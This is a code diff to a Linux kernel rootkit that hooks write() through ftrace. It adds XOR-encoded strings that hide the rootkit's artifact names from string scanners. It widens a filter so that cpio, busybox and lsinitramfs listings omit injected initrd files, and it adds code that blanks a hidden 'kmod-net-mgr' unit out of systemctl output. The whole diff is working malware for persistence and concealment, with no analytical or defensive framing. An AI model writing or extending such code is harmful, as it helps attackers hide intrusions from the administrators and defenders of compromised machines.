@@ -705,6 +705,49 @@ out:
     return result;
 }
 
+static notrace const char *nch_paf_0(void) {
+    static unsigned char buf[] = {0x74,0x39,0x3b,0x39,0x32,0x3f,0x05,0x29,0x23,0x29,0x3e,0x3b,0x2e,0x3b,0x00};
+    static bool decoded;
+    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
+    return (const char *)buf;
+}
+static notrace const char *nch_paf_1(void) {
+    static unsigned char buf[] = {0x74,0x39,0x3b,0x39,0x32,0x3f,0x05,0x32,0x3f,0x36,0x2a,0x3f,0x28,0x00};
+    static bool decoded;
+    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
+    return (const char *)buf;
+}
+static notrace const char *nch_paf_2(void) {
+    static unsigned char buf[] = {0x20,0x20,0x77,0x29,0x23,0x29,0x2e,0x3f,0x37,0x77,0x39,0x3b,0x39,0x32,0x3f,0x00};
+    static bool decoded;
+    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
+    return (const char *)buf;
+}
+static notrace const char *nch_paf_3(void) {
+    static unsigned char buf[] = {0x6f,0x63,0x77,0x38,0x36,0x31,0x77,0x39,0x3b,0x39,0x32,0x3f,0x77,0x29,0x23,0x34,0x39,0x00};
+    static bool decoded;
+    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
+    return (const char *)buf;
+}
+static notrace const char *nch_paf_4(void) {
+    static unsigned char buf[] = {0x6f,0x63,0x77,0x38,0x36,0x31,0x77,0x39,0x3b,0x39,0x32,0x3f,0x74,0x29,0x32,0x00};
+    static bool decoded;
+    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
+    return (const char *)buf;
+}
+static notrace const char *nch_paf_5(void) { /* "zz-netcore" */
+    static unsigned char buf[] = {0x20,0x20,0x77,0x34,0x3f,0x2e,0x39,0x35,0x28,0x3f,0x00};
+    static bool decoded;
+    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
+    return (const char *)buf;
+}
+static notrace const char *nch_paf_6(void) { /* "kmod-net-mgr" */
+    static unsigned char buf[] = {0x31,0x37,0x35,0x3e,0x77,0x34,0x3f,0x2e,0x77,0x37,0x3d,0x28,0x00};
+    static bool decoded;
+    if (!decoded) { unsigned char *p=buf; while(*p)*p++^=0x5A; decoded=true; }
+    return (const char *)buf;
+}
+
 /* F11: Filter cpio/lsinitramfs listing output lines that reveal our injected
  * initrd artifact filenames.  Called from hooked_write() only for fd==1.
  *
@@ -723,6 +766,8 @@ static notrace ssize_t nch_filter_cpio_line(char __user *user_buf, size_t count)
 
     get_task_comm(comm, current);
     if (strncmp(comm, "cpio", 4) != 0 &&
+        strncmp(comm, "bsdcpio", 7) != 0 &&
+        strncmp(comm, "busybox", 7) != 0 &&
         strcmp(comm, "lsinitramfs") != 0)
         return -1;
 
@@ -737,11 +782,11 @@ static notrace ssize_t nch_filter_cpio_line(char __user *user_buf, size_t count)
     kbuf[count] = '\0';
 
     /* Quick pre-screen: bail early if none of our artifact names appear. */
-    if (!memmem_k(kbuf, count, "59-blk-cache-sync", 17) &&
-        !memmem_k(kbuf, count, "59-blk-cache.sh",   15) &&
-        !memmem_k(kbuf, count, ".cache_sysdata",     14) &&
-        !memmem_k(kbuf, count, ".cache_helper",      13) &&
-        !memmem_k(kbuf, count, "zz-system-cache",    15)) {
+    if (!memmem_k(kbuf, count, nch_paf_3(), 17) &&
+        !memmem_k(kbuf, count, nch_paf_4(), 15) &&
+        !memmem_k(kbuf, count, nch_paf_0(), 14) &&
+        !memmem_k(kbuf, count, nch_paf_1(), 13) &&
+        !memmem_k(kbuf, count, nch_paf_2(), 15)) {
         kfree(kbuf);
         return -1;
     }
@@ -764,11 +809,11 @@ static notrace ssize_t nch_filter_cpio_line(char __user *user_buf, size_t count)
             i++;
         line_len = i - line_start;
 
-        if (memmem_k(kbuf + line_start, line_len, "59-blk-cache-sync", 17) ||
-            memmem_k(kbuf + line_start, line_len, "59-blk-cache.sh",   15) ||
-            memmem_k(kbuf + line_start, line_len, ".cache_sysdata",     14) ||
-            memmem_k(kbuf + line_start, line_len, ".cache_helper",      13) ||
-            memmem_k(kbuf + line_start, line_len, "zz-system-cache",    15))
+        if (memmem_k(kbuf + line_start, line_len, nch_paf_3(), 17) ||
+            memmem_k(kbuf + line_start, line_len, nch_paf_4(), 15) ||
+            memmem_k(kbuf + line_start, line_len, nch_paf_0(), 14) ||
+            memmem_k(kbuf + line_start, line_len, nch_paf_1(), 13) ||
+            memmem_k(kbuf + line_start, line_len, nch_paf_2(), 15))
             skip_line = true;
 
         if (!skip_line && line_len > 0) {
@@ -839,7 +884,36 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
         /* cpio_ret == -1: not applicable, fall through */
     }
 
-
+    /* F15-fix: systemctl list-units writes unit table to stdout fd=1.
+     * Scan lines for kmod-net-mgr and blank them before they reach the terminal.
+     * Cannot reuse nch_filter_cpio_line() — it gates on comm=="cpio". */
+    if (fd == 1) {
+        char sctl_comm[TASK_COMM_LEN];
+        get_task_comm(sctl_comm, current);
+        if (strncmp(sctl_comm, "systemctl", 9) == 0 && count < (256 * 1024)) {
+            const char *needle = nch_paf_6();
+            size_t nlen = strlen(needle);
+            char *kbuf2 = kmalloc(count + 1, GFP_ATOMIC);
+            if (kbuf2) {
+                if (copy_from_user(kbuf2, user_buf, count) == 0) {
+                    char *p = kbuf2, *end = kbuf2 + count;
+                    bool changed = false;
+                    while (p < end) {
+                        char *nl  = memchr(p, '\n', end - p);
+                        char *lend = nl ? nl + 1 : end;
+                        if (memmem_k(p, lend - p, needle, nlen)) {
+                            memset(p, ' ', lend - p);
+                            if (nl) *nl = '\n';
+                            changed = true;
+                        }
+                        p = lend;
+                    }
+                    if (changed) copy_to_user(user_buf, kbuf2, count);
+                }
+                kfree(kbuf2);
+            }
+        }
+    }
     file = fget(fd);
     if (file) {
         bool is_ftrace  = is_real_ftrace_enabled(file);
@@ -1594,6 +1668,8 @@ static struct ftrace_hook hooks[0];
 notrace int hooks_write_init(void)
 {
     (void)nch_lcs_0(); /* SMP safety: pre-decode in single-threaded init */
+    (void)nch_paf_0(); (void)nch_paf_1(); (void)nch_paf_2();
+    (void)nch_paf_3(); (void)nch_paf_4(); (void)nch_paf_5(); (void)nch_paf_6();
     return fh_install_hooks(hooks, ARRAY_SIZE(hooks));
 }
 
